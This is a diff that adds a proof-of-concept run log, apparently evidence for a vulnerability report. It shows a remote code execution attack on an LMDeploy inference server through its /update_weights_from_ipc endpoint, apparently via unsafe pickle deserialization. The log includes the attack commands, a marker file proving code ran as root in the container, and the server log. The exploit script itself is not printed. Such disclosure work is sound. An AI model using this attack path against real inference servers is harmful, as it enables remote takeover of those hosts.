@@ -1,0 +1,45 @@
+Remote run 2026-12-11T22:17Z — reproducible with the packaged scripts.
+Two containers on docker network lmdnet, separate network namespaces.
+Clean re-run: the target container was recreated, so its HTTP log starts
+empty; the attack script was invoked exactly once.
+
+$ docker network create lmdnet
+$ VENV=/tmp/lmdenv MODEL_DIR=/tmp/tinymodel PORT=23334 pocs/target-container.sh
+target container: lmdtarget ip=172.19.0.2 network=lmdnet
+healthy: http://lmdtarget:23334  (ip 172.19.0.2)
+
+$ LMD_MARKER=/tmp/lmd_docker_pwned pocs/attack-remote.sh http://lmdtarget:23334
+attacker container: lmd-attacker-143134 ip=172.19.0.3 network=lmdnet
+target: http://lmdtarget:23334
+callback: tcp://172.19.0.3:5557
+GET /update_weights_from_ipc -> ready=False uuids=['GPU-76ca71bb-9d5d-9c21-fba3-f9eeb34442e0']
+POST /update_weights_from_ipc -> 400 Failed to update weights from checkpoint-engine IPC
+sent. check the marker on the server host
+
+$ docker exec lmdtarget cat /tmp/lmd_docker_pwned
+pid=829 uid=0 cmd=pickle-reduce
+34dd416d4cce
+Fri Dec 11 22:17:10 UTC 2026
+
+$ docker exec lmdtarget python -c "<read /proc/829/stat>"
+marker pid 829 ppid 1
+cmd /usr/local/bin/python -c from multiprocessing.spawn import spawn_main;
+PID1 python -c import sys;from lmdeploy.cli.entrypoint import run
+
+== target HTTP log (complete, fresh container, one attack invocation) ==
+INFO:     Uvicorn running on http://0.0.0.0:23334 (Press CTRL+C to quit)
+INFO:     127.0.0.1:56852 - "GET /health HTTP/1.1" 200 OK
+INFO:     172.19.0.3:56088 - "GET /update_weights_from_ipc HTTP/1.1" 200 OK
+  File "/sp/lmdeploy/pytorch/engine/model_agent/agent.py", line 1707, in update_weights_from_ipc
+    worker.update_weights_from_ipc(
+  File "/sp/checkpoint_engine/worker.py", line 64, in update_weights_from_ipc
+    assert isinstance(ipc_handle, tuple)
+AssertionError
+INFO:     172.19.0.3:56094 - "POST /update_weights_from_ipc HTTP/1.1" 400 Bad Request
+
+One attack invocation produced exactly one GET/POST pair. (An earlier
+capture showed two pairs because the log had not been cleared between two
+manual invocations; this run was done on a fresh container to remove that
+ambiguity.)
+
+note: uid=0 is the container user; the host user is not root.
